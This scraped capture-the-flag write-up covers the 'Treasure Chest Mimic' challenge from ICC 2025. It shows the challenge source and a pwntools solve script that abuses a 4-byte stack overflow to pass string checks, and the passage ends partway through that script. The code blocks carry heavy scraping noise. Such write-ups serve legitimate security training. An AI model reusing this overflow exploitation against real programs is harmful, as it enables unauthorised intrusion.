@@ -1,0 +1,6285 @@
+<!-- 来源：https://h4ckyou.github.io/posts/icc25-writeup/ ｜ 抓取：2026-10-13 17:58 ｜ 发布：2026-05-13 -->
+# International Cybersecurity Challenge (ICC) Writeup
+
+> 赛事：2025ICC ｜ 方向：collections ｜ 原文：https://h4ckyou.github.io/posts/icc25-writeup/
+> 发布日期：2026-05-13 ｜ 抓取日期：2026-10-13
+> 用途：本机离线查阅（`kb search --kind ctfwp`）。**版权归原作者**，不外发、不再分发。
+
+## International Cybersecurity Challenge (ICC) - Tokyo Japan
+
+In this blog post, I’ll be sharing writeups for some of the challenges I solved during the International Cybersecurity Challenge (ICC). This writeup is coming a bit later than planned, but better late than never 😄
+
+I also wrote a separate post covering my overall experience and journey throughout the competition, which you can check out here .
+
+These are the challenges I solved during the competition, completing 3 out of the 6 available challenges:
+
+Treasure Chest Mimic (8/8)
+
+Global Sort (8/8)
+
+Hoard (3/8)
+
+### Treasure Chest Mimic
+
+#### Challenge Information
+
+Name : Treasure Chest Mimic
+
+Desc : A Mimic appears!
+
+Author : hugeh0ge
+
+Challenge files are available: link
+
+#### Program Exploitation
+
+After decompressing the archive we get the files extracted in a directory called mimic .
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+```
+
+| mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure $ tar xf firectf_icc-2025-whylz_distfiles_mimic-8bbd269ee3959e7ef2767e5158227761.tar 
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure $ ls firectf_icc-2025-whylz_distfiles_mimic-8bbd269ee3959e7ef2767e5158227761.tar mimic
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure $ cd mimic/
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ ls -l total 36 -rwxr-xr-x 1 mark mark 16448 Jan 1 1970 chal -rw-r--r-- 1 mark mark 1168 Jan 1 1970 chal.c -rw-r--r-- 1 mark mark 128 Jan 1 1970 docker-compose.yml -rw-r--r-- 1 mark mark 356 Jan 1 1970 Dockerfile -rw-r--r-- 1 mark mark 25 Jan 1 1970 flag.txt
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ |
+
+```
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure
+$ 
+tar 
+xf firectf_icc-2025-whylz_distfiles_mimic-8bbd269ee3959e7ef2767e5158227761.tar 
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure
+$ 
+ls
+
+firectf_icc-2025-whylz_distfiles_mimic-8bbd269ee3959e7ef2767e5158227761.tar mimic
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure
+$ 
+cd 
+mimic/
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$ 
+ls
+ 
+-l
+
+total 36
+
+-rwxr-xr-x
+ 1 mark mark 16448 Jan 1 1970 chal
+
+-rw-r--r--
+ 1 mark mark 1168 Jan 1 1970 chal.c
+
+-rw-r--r--
+ 1 mark mark 128 Jan 1 1970 docker-compose.yml
+
+-rw-r--r--
+ 1 mark mark 356 Jan 1 1970 Dockerfile
+
+-rw-r--r--
+ 1 mark mark 25 Jan 1 1970 flag.txt
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$
+```
+
+We are given the whole challenge setup including the source code.
+
+Here are the docker related files.
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+```
+
+| mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ cat docker-compose.yml 
+services:
+ mimic:
+ build:
+ context: . dockerfile: Dockerfile
+ ports:
+ - "5011:5011" privileged: true mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ cat Dockerfile 
+FROM ubuntu:24.04
+
+RUN apt-get -y update --fix-missing RUN apt-get -y upgrade
+RUN apt-get -y update --fix-missing FROM pwn.red/jail@sha256:ee52ad5fd6cfed7fd8ea30b09792a6656045dd015f9bef4edbbfa2c6e672c28c
+COPY --from = 0 / /srv
+RUN mkdir /srv/app
+COPY ./chal /srv/app/run
+COPY ./flag.txt /srv/app/
+
+ENV JAIL_MEM = 100M JAIL_TIME = 300 JAIL_PORT = 5011
+EXPOSE 5011
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ |
+
+```
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$ 
+cat 
+docker-compose.yml 
+services:
+ mimic:
+ build:
+ context: 
+.
+
+ dockerfile: Dockerfile
+ ports:
+ - 
+"5011:5011"
+
+ privileged: 
+true
+
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$ 
+cat 
+Dockerfile 
+FROM ubuntu:24.04
+
+RUN apt-get 
+-y
+ update 
+--fix-missing
+
+RUN apt-get 
+-y
+ upgrade
+RUN apt-get 
+-y
+ update 
+--fix-missing
+
+FROM pwn.red/jail@sha256:ee52ad5fd6cfed7fd8ea30b09792a6656045dd015f9bef4edbbfa2c6e672c28c
+COPY 
+--from
+=
+0 / /srv
+RUN 
+mkdir
+ /srv/app
+COPY ./chal /srv/app/run
+COPY ./flag.txt /srv/app/
+
+ENV 
+JAIL_MEM
+=
+100M 
+JAIL_TIME
+=
+300 
+JAIL_PORT
+=
+5011
+EXPOSE 5011
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$
+```
+
+Nothing out of the ordinary, here are the binary security mitigations and protections:
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+```
+
+| mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ file chal
+chal: ELF 64-bit LSB pie executable, x86-64, version 1 ( SYSV ) , dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1] = 0a79945194cf53d84202f368d4ec9dfb04562ed8, for GNU/Linux 3.2.0, not stripped
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ checksec chal [ * ] '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal' Arch: amd64-64-little
+ RELRO: Partial RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ Stripped: No
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ |
+
+```
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$ 
+file chal
+chal: ELF 64-bit LSB pie executable, x86-64, version 1 
+(
+SYSV
+)
+, dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]
+=
+0a79945194cf53d84202f368d4ec9dfb04562ed8, 
+for 
+GNU/Linux 3.2.0, not stripped
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$ 
+checksec chal
+
+[
+*
+]
+ 
+'/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal'
+
+ Arch: amd64-64-little
+ RELRO: Partial RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ Stripped: No
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$
+```
+
+There’s no Stack Canary and it was compiled with Partial RELRO meaning the Global Offset Table is writable.
+
+Since we are provided with the source code there’s no need for reversing.
+
+Here’s the source:
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+58
+59
+60 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+58
+59
+60
+```
+
+| /*
+ * gcc chal.c -o chal -fno-stack-protector
+ */ #include <stdio.h> #include <stdlib.h> #include <string.h> int cnt ; char MIMIC_NAME [] = "Name: Mimic1" ; char MIMIC_HP [] = "HP: 144" ; char MIMIC_MP [] = "MP: 255" ; void read_line ( char * buf ) { for ( int i = 0 ; i < 32 ; i ++ ) { int c = getchar (); if ( c == EOF || c == '\0' || c == '\n' ) { buf [ i ] = '\0' ; return ; } buf [ i ] = ( char ) c ; } } int main ( void ) { setbuf ( stdout , NULL ); char status [ 28 ]; memset ( status , '\xff' , sizeof ( status )); puts ( "Mimic: If you can mimic me, I will give you the flag!" ); while ( 1 ) { int give_more_chances = 0 ; read_line ( status ); cnt = 0 ; cnt += strcmp ( status , MIMIC_NAME ) == 0 ; cnt += strcmp ( status + sizeof ( MIMIC_NAME ), MIMIC_HP ) == 0 ; cnt += strcmp ( status + sizeof ( MIMIC_NAME ) + sizeof ( MIMIC_HP ), MIMIC_MP ) == 0 ; if ( cnt == 3 ) { puts ( "Mimic: Well done! You perfectly mimicked me :)" ); system ( "cat ./flag*" ); return 0 ; } if ( cnt >= 2 ) { give_more_chances = 1 ; } if ( ! give_more_chances ) break ; puts ( "Mimic: Almost! I give you another chance." ); } puts ( "Mimic: You failed." ); } |
+
+```
+/*
+ * gcc chal.c -o chal -fno-stack-protector
+ */
+
+#include
+ 
+<stdio.h>
+
+#include
+ 
+<stdlib.h>
+
+#include
+ 
+<string.h>
+
+int
+ 
+cnt
+;
+
+char
+ 
+MIMIC_NAME
+[]
+ 
+=
+ 
+"Name: Mimic1"
+;
+
+char
+ 
+MIMIC_HP
+[]
+ 
+=
+ 
+"HP: 144"
+;
+
+char
+ 
+MIMIC_MP
+[]
+ 
+=
+ 
+"MP: 255"
+;
+
+void
+ 
+read_line
+(
+char
+ 
+*
+buf
+)
+ 
+{
+
+ 
+for
+ 
+(
+int
+ 
+i
+=
+0
+;
+ 
+i
+<
+32
+;
+ 
+i
+++
+)
+ 
+{
+
+ 
+int
+ 
+c
+ 
+=
+ 
+getchar
+();
+
+ 
+if
+ 
+(
+c
+ 
+==
+ 
+EOF
+ 
+||
+ 
+c
+ 
+==
+ 
+'\0'
+ 
+||
+ 
+c
+ 
+==
+ 
+'\n'
+)
+ 
+{
+
+ 
+buf
+[
+i
+]
+ 
+=
+ 
+'\0'
+;
+
+ 
+return
+;
+
+ 
+}
+
+ 
+buf
+[
+i
+]
+ 
+=
+ 
+(
+char
+)
+c
+;
+
+ 
+}
+
+}
+
+int
+ 
+main
+(
+void
+)
+ 
+{
+
+ 
+setbuf
+(
+stdout
+,
+ 
+NULL
+);
+
+ 
+char
+ 
+status
+[
+28
+];
+
+ 
+memset
+(
+status
+,
+ 
+'\xff'
+,
+ 
+sizeof
+(
+status
+));
+
+ 
+puts
+(
+"Mimic: If you can mimic me, I will give you the flag!"
+);
+
+ 
+while
+ 
+(
+1
+)
+ 
+{
+
+ 
+int
+ 
+give_more_chances
+ 
+=
+ 
+0
+;
+
+ 
+read_line
+(
+status
+);
+
+ 
+cnt
+ 
+=
+ 
+0
+;
+
+ 
+cnt
+ 
++=
+ 
+strcmp
+(
+status
+,
+ 
+MIMIC_NAME
+)
+ 
+==
+ 
+0
+;
+
+ 
+cnt
+ 
++=
+ 
+strcmp
+(
+status
++
+sizeof
+(
+MIMIC_NAME
+),
+ 
+MIMIC_HP
+)
+ 
+==
+ 
+0
+;
+
+ 
+cnt
+ 
++=
+ 
+strcmp
+(
+status
++
+sizeof
+(
+MIMIC_NAME
+)
++
+sizeof
+(
+MIMIC_HP
+),
+ 
+MIMIC_MP
+)
+ 
+==
+ 
+0
+;
+
+ 
+if
+ 
+(
+cnt
+ 
+==
+ 
+3
+)
+ 
+{
+
+ 
+puts
+(
+"Mimic: Well done! You perfectly mimicked me :)"
+);
+
+ 
+system
+(
+"cat ./flag*"
+);
+
+ 
+return
+ 
+0
+;
+
+ 
+}
+
+ 
+if
+ 
+(
+cnt
+ 
+>=
+ 
+2
+)
+ 
+{
+
+ 
+give_more_chances
+ 
+=
+ 
+1
+;
+
+ 
+}
+
+ 
+if
+ 
+(
+!
+give_more_chances
+)
+ 
+break
+;
+
+ 
+puts
+(
+"Mimic: Almost! I give you another chance."
+);
+
+ 
+}
+
+ 
+puts
+(
+"Mimic: You failed."
+);
+
+}
+```
+
+There really isn’t much code involved here, and the objective becomes fairly obvious after a quick look through the code.
+
+Our goal is to make the variable cnt equal to 3, which causes the program to print the flag.
+
+To better understand the challenge, here’s a simplified overview of the program’s behavior.
+
+A stack buffer named status is initialized with the value 0xff at the start of execution. The program then enters a loop where it resets the variable give_more_chances to 0 before reading up to 32 bytes of user input into status .
+
+Afterwards, the program compares our input against several predefined strings. For every successful match, cnt is incremented, and once all checks succeed, cnt becomes 3.
+
+If cnt is greater than or equal to 2 , the program updates give_more_chances to 1, allowing us another attempt at the comparison logic. Otherwise, execution breaks out of the loop and the program exits.
+
+So the goal is clear:
+
+Ensure our input satisfies the required string comparisons
+
+Reach a final value of cnt == 3
+
+Here’s the snippet responsible for the check
+
+| 1
+2
+3
+4
+5
+6
+7
+8 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+```
+
+| char MIMIC_NAME [] = "Name: Mimic1" ; char MIMIC_HP [] = "HP: 144" ; char MIMIC_MP [] = "MP: 255" ; cnt = 0 ; cnt += strcmp ( status , MIMIC_NAME ) == 0 ; cnt += strcmp ( status + sizeof ( MIMIC_NAME ), MIMIC_HP ) == 0 ; cnt += strcmp ( status + sizeof ( MIMIC_NAME ) + sizeof ( MIMIC_HP ), MIMIC_MP ) == 0 ; |
+
+```
+char
+ 
+MIMIC_NAME
+[]
+ 
+=
+ 
+"Name: Mimic1"
+;
+
+char
+ 
+MIMIC_HP
+[]
+ 
+=
+ 
+"HP: 144"
+;
+
+char
+ 
+MIMIC_MP
+[]
+ 
+=
+ 
+"MP: 255"
+;
+
+cnt
+ 
+=
+ 
+0
+;
+
+cnt
+ 
++=
+ 
+strcmp
+(
+status
+,
+ 
+MIMIC_NAME
+)
+ 
+==
+ 
+0
+;
+
+cnt
+ 
++=
+ 
+strcmp
+(
+status
++
+sizeof
+(
+MIMIC_NAME
+),
+ 
+MIMIC_HP
+)
+ 
+==
+ 
+0
+;
+
+cnt
+ 
++=
+ 
+strcmp
+(
+status
++
+sizeof
+(
+MIMIC_NAME
+)
++
+sizeof
+(
+MIMIC_HP
+),
+ 
+MIMIC_MP
+)
+ 
+==
+ 
+0
+;
+```
+
+Although it seems very straight forward but it actually isn’t.
+
+Firstly we can calculate the total length of the expected string:
+
+| 1
+2
+3
+4
+5
+6 |
+
+```
+1
+2
+3
+4
+5
+6
+```
+
+| mark@rwx:~/Desktop/Writeups/h4ckyou.github.io $ python3
+Python 3.12.3 ( main, Mar 23 2026, 19:04:32 ) [ GCC 13.3.0] on linux
+Type "help" , "copyright" , "credits" or "license" for more information. >>> len ( "Name: Mimic1 " ) + len ( "HP: 144 " ) + len ( "MP: 255 " ) 29 >>> |
+
+```
+mark@rwx:~/Desktop/Writeups/h4ckyou.github.io
+$ 
+python3
+Python 3.12.3 
+(
+main, Mar 23 2026, 19:04:32
+)
+ 
+[
+GCC 13.3.0] on linux
+Type 
+"help"
+, 
+"copyright"
+, 
+"credits"
+ or 
+"license"
+ 
+for 
+more information.
+
+>>>
+ len
+(
+"Name: Mimic1 "
+)
+ + len
+(
+"HP: 144 "
+)
+ + len
+(
+"MP: 255 "
+)
+
+29
+
+>>>
+```
+
+The extra space character is to account for null termination in C-strings.
+
+So we have it, we just need 29 bytes (although the buffer can only hold up to 28 bytes).
+
+An idea would be to just arrange the string sequentially in memory as it expects.
+
+But trying that wouldn’t work, as you can see here:
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+```
+
+| mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ python3 solve.py [ * ] '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal' Arch: amd64-64-little
+ RELRO: Partial RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ Stripped: No [ +] Starting local process '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal' : pid 10301 [ DEBUG] Sent 0x1e bytes:
+ 00000000 4e 61 6d 65 3a 20 4d 69 6d 69 63 31 00 48 50 3a │Name│: Mi│mic1│·HP:│
+ 00000010 20 31 34 34 00 4d 50 3a 20 32 35 35 00 0a │ 144│·MP:│ 255│··│
+ 0000001e [ * ] Switching to interactive mode [ * ] Process '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal' stopped with exit code 0 ( pid 10301 ) [ DEBUG] Received 0x49 bytes:
+ b 'Mimic: If you can mimic me, I will give you the flag!\n' b 'Mimic: You failed.\n' Mimic: If you can mimic me, I will give you the flag!
+Mimic: You failed. [ * ] Got EOF while reading in interactive |
+
+```
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$ 
+python3 solve.py 
+
+[
+*
+]
+ 
+'/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal'
+
+ Arch: amd64-64-little
+ RELRO: Partial RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ Stripped: No
+
+[
++] Starting 
+local 
+process 
+'/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal'
+: pid 10301
+
+[
+DEBUG] Sent 0x1e bytes:
+ 00000000 4e 61 6d 65 3a 20 4d 69 6d 69 63 31 00 48 50 3a │Name│: Mi│mic1│·HP:│
+ 00000010 20 31 34 34 00 4d 50 3a 20 32 35 35 00 0a │ 144│·MP:│ 255│··│
+ 0000001e
+
+[
+*
+]
+ Switching to interactive mode
+
+[
+*
+]
+ Process 
+'/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal'
+ stopped with 
+exit 
+code 0 
+(
+pid 10301
+)
+
+[
+DEBUG] Received 0x49 bytes:
+ b
+'Mimic: If you can mimic me, I will give you the flag!\n'
+
+ b
+'Mimic: You failed.\n'
+
+Mimic: If you can mimic me, I will give you the flag!
+Mimic: You failed.
+
+[
+*
+]
+ Got EOF 
+while 
+reading 
+in 
+interactive
+```
+
+The code:
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+```
+
+| def solve (): string_one = b " Name: Mimic1 \0 " string_two = b " HP: 144 \0 " string_three = b " MP: 255 \0 " payload = string_one + string_two + string_three io . sendline ( payload ) io . interactive () |
+
+```
+def
+ 
+solve
+():
+
+ 
+string_one
+ 
+=
+ 
+b
+"
+Name: Mimic1
+\0
+"
+
+ 
+string_two
+ 
+=
+ 
+b
+"
+HP: 144
+\0
+"
+
+ 
+string_three
+ 
+=
+ 
+b
+"
+MP: 255
+\0
+"
+
+ 
+payload
+ 
+=
+ 
+string_one
+ 
++
+ 
+string_two
+ 
++
+ 
+string_three
+
+ 
+ 
+io
+.
+sendline
+(
+payload
+)
+
+ 
+io
+.
+interactive
+()
+```
+
+But why?
+
+Well, if you look at the function read_line :
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+```
+
+| void read_line ( char * buf ) { for ( int i = 0 ; i < 32 ; i ++ ) { int c = getchar (); if ( c == EOF || c == '\0' || c == '\n' ) { buf [ i ] = '\0' ; return ; } buf [ i ] = ( char ) c ; } } |
+
+```
+void
+ 
+read_line
+(
+char
+ 
+*
+buf
+)
+ 
+{
+
+ 
+for
+ 
+(
+int
+ 
+i
+=
+0
+;
+ 
+i
+<
+32
+;
+ 
+i
+++
+)
+ 
+{
+
+ 
+int
+ 
+c
+ 
+=
+ 
+getchar
+();
+
+ 
+if
+ 
+(
+c
+ 
+==
+ 
+EOF
+ 
+||
+ 
+c
+ 
+==
+ 
+'\0'
+ 
+||
+ 
+c
+ 
+==
+ 
+'\n'
+)
+ 
+{
+
+ 
+buf
+[
+i
+]
+ 
+=
+ 
+'\0'
+;
+
+ 
+return
+;
+
+ 
+}
+
+ 
+buf
+[
+i
+]
+ 
+=
+ 
+(
+char
+)
+c
+;
+
+ 
+}
+
+}
+```
+
+It stops reading if it encounters EOF, null byte or new line
+
+Btw End Of File (EOF) is just -1 ..
+
+| 1 |
+
+```
+1
+```
+
+| #define EOF (-1) |
+
+```
+#define EOF (-1)
+```
+
+Another condition for it to stop is if the loop reaches 32 .
+
+Also, remember that strcmp stops comparing once it hits a null byte (read the man page 😄)
+
+This means we can’t just place null bytes between the strings we want to match, since the comparison would stop immediately and the remaining checks would fail.
+
+There’s a bug in this program though, a buffer overflow, although it only gives us 4 bytes write past the bounds of the status buffer.
+
+Looking at the stack view in IDA, we see that after status is the give_more_chances variable.
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+```
+
+| int __fastcall main ( int argc , const char ** argv , const char ** envp ) { char s [ 28 ]; // [rsp+0h] [rbp-20h] BYREF int v5 ; // [rsp+1Ch] [rbp-4h] setbuf ( _bss_start , 0LL ); memset ( s , - 1 , sizeof ( s )); puts ( "Mimic: If you can mimic me, I will give you the flag!" ); while ( 1 ) { v5 = 0 ; read_line ( s ); cnt = 0 ; cnt = strcmp ( s , MIMIC_NAME ) == 0 ; cnt += strcmp ( & s [ 13 ], MIMIC_HP ) == 0 ; cnt += strcmp ( & s [ 21 ], MIMIC_MP ) == 0 ; if ( cnt == 3 ) { puts ( "Mimic: Well done! You perfectly mimicked me :)" ); system ( "cat ./flag*" ); return 0 ; } if ( cnt > 1 ) v5 = 1 ; if ( ! v5 ) break ; puts ( "Mimic: Almost! I give you another chance." ); } puts ( "Mimic: You failed." ); return 0 ; } |
+
+```
+int
+ 
+__fastcall
+ 
+main
+(
+int
+ 
+argc
+,
+ 
+const
+ 
+char
+ 
+**
+argv
+,
+ 
+const
+ 
+char
+ 
+**
+envp
+)
+
+{
+
+ 
+char
+ 
+s
+[
+28
+];
+ 
+// [rsp+0h] [rbp-20h] BYREF
+
+ 
+int
+ 
+v5
+;
+ 
+// [rsp+1Ch] [rbp-4h]
+
+ 
+setbuf
+(
+_bss_start
+,
+ 
+0LL
+);
+
+ 
+memset
+(
+s
+,
+ 
+-
+1
+,
+ 
+sizeof
+(
+s
+));
+
+ 
+puts
+(
+"Mimic: If you can mimic me, I will give you the flag!"
+);
+
+ 
+while
+ 
+(
+ 
+1
+ 
+)
+
+ 
+{
+
+ 
+v5
+ 
+=
+ 
+0
+;
+
+ 
+read_line
+(
+s
+);
+
+ 
+cnt
+ 
+=
+ 
+0
+;
+
+ 
+cnt
+ 
+=
+ 
+strcmp
+(
+s
+,
+ 
+MIMIC_NAME
+)
+ 
+==
+ 
+0
+;
+
+ 
+cnt
+ 
++=
+ 
+strcmp
+(
+&
+s
+[
+13
+],
+ 
+MIMIC_HP
+)
+ 
+==
+ 
+0
+;
+
+ 
+cnt
+ 
++=
+ 
+strcmp
+(
+&
+s
+[
+21
+],
+ 
+MIMIC_MP
+)
+ 
+==
+ 
+0
+;
+
+ 
+if
+ 
+(
+ 
+cnt
+ 
+==
+ 
+3
+ 
+)
+
+ 
+{
+
+ 
+puts
+(
+"Mimic: Well done! You perfectly mimicked me :)"
+);
+
+ 
+system
+(
+"cat ./flag*"
+);
+
+ 
+return
+ 
+0
+;
+
+ 
+}
+
+ 
+if
+ 
+(
+ 
+cnt
+ 
+>
+ 
+1
+ 
+)
+
+ 
+v5
+ 
+=
+ 
+1
+;
+
+ 
+if
+ 
+(
+ 
+!
+v5
+ 
+)
+
+ 
+break
+;
+
+ 
+puts
+(
+"Mimic: Almost! I give you another chance."
+);
+
+ 
+}
+
+ 
+puts
+(
+"Mimic: You failed."
+);
+
+ 
+return
+ 
+0
+;
+
+}
+```
+
+We can overwrite that variable, but it’s only useful for the check that verifies whether it is non-zero, giving us another chance to get the flag.
+
+The reason it’s only useful there is because the variable gets reset to zero at the beginning of every loop iteration.
+
+What now?
+
+Well we somehow need to pass in null terminated strings while ensuring that we get another chance.
+
+Recall that after the status buffer is the give_more_chances , this means there’s a way to make the third strcmp check to pass.
+
+It would pass if give_more_chances is 0 , and this is true because it is initialized to zero at the start of the while loop.
+
+Incase this is confusing here’s the stack:
+
+| 1 |
+
+```
+1
+```
+
+| [STRING ONE] [STRING TWO] [STRING THREE] [GIVE MORE CHANCE VARIABLE] |
+
+```
+[STRING ONE] [STRING TWO] [STRING THREE] [GIVE MORE CHANCE VARIABLE]
+```
+
+Because give_more_chances is at the point of the strcmp check this means we can make string three comparism pass.
+
+The way to achieve this is to leverage the buffer overflow to overwrite the variable to 1 and as well set string three (no need to add null byte).
+
+On the second chance, we simply update string two , then the check would be true for string2 & string3 giving us another chance.
+
+On the third chance we set string one , and all checks will be true.
+
+With that cnt becomes 3 and we get the flag.
+
+Here’s the solve script:
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+58
+59
+60 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+58
+59
+60
+```
+
+| #!/usr/bin/env python3
+# -*- coding: utf-8 -*- from pwn import * exe = context . binary = ELF ( ' chal ' ) context . terminal = [ ' gnome-terminal ' , ' --maximize ' , ' -e ' ] context . log_level = ' info ' def start ( argv = [], * a , ** kw ): if args . GDB : return gdb . debug ([ exe . path ] + argv , gdbscript = gdbscript , * a , ** kw ) elif args . REMOTE : return remote ( sys . argv [ 1 ], sys . argv [ 2 ], * a , ** kw ) else : return process ([ exe . path ] + argv , * a , ** kw ) gdbscript = ''' brva 0x1302
+continue ''' . format ( ** locals ()) #===========================================================
+# EXPLOIT GOES HERE
+#=========================================================== def init (): global io io = start () def solve (): string_one = b " Name: Mimic1 " string_two = b " HP: 144 " string_three = b " MP: 255 " size_one = len ( string_one ) + len ( string_two ) + 2 payload = b " A " * ( size_one ) + string_three + b " \x01 " io . sendline ( payload ) size_two = len ( string_one ) + 1 payload = b " A " * ( size_two ) + string_two io . sendline ( payload ) io . sendline ( string_one ) io . interactive () def main (): init () solve () if __name__ == ' __main__ ' : main () |
+
+```
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+
+from
+ 
+pwn
+ 
+import
+ 
+*
+
+exe
+ 
+=
+ 
+context
+.
+binary
+ 
+=
+ 
+ELF
+(
+'
+chal
+'
+)
+
+context
+.
+terminal
+ 
+=
+ 
+[
+'
+gnome-terminal
+'
+,
+ 
+'
+--maximize
+'
+,
+ 
+'
+-e
+'
+]
+
+context
+.
+log_level
+ 
+=
+ 
+'
+info
+'
+
+def
+ 
+start
+(
+argv
+=
+[],
+ 
+*
+a
+,
+ 
+**
+kw
+):
+
+ 
+if
+ 
+args
+.
+GDB
+:
+
+ 
+return
+ 
+gdb
+.
+debug
+([
+exe
+.
+path
+]
+ 
++
+ 
+argv
+,
+ 
+gdbscript
+=
+gdbscript
+,
+ 
+*
+a
+,
+ 
+**
+kw
+)
+
+ 
+elif
+ 
+args
+.
+REMOTE
+:
+ 
+ 
+return
+ 
+remote
+(
+sys
+.
+argv
+[
+1
+],
+ 
+sys
+.
+argv
+[
+2
+],
+ 
+*
+a
+,
+ 
+**
+kw
+)
+
+ 
+else
+:
+
+ 
+return
+ 
+process
+([
+exe
+.
+path
+]
+ 
++
+ 
+argv
+,
+ 
+*
+a
+,
+ 
+**
+kw
+)
+
+gdbscript
+ 
+=
+ 
+'''
+
+brva 0x1302
+continue
+
+'''
+.
+format
+(
+**
+locals
+())
+
+#===========================================================
+# EXPLOIT GOES HERE
+#===========================================================
+
+def
+ 
+init
+():
+
+ 
+global
+ 
+io
+
+ 
+io
+ 
+=
+ 
+start
+()
+
+def
+ 
+solve
+():
+
+ 
+string_one
+ 
+=
+ 
+b
+"
+Name: Mimic1
+"
+
+ 
+string_two
+ 
+=
+ 
+b
+"
+HP: 144
+"
+
+ 
+string_three
+ 
+=
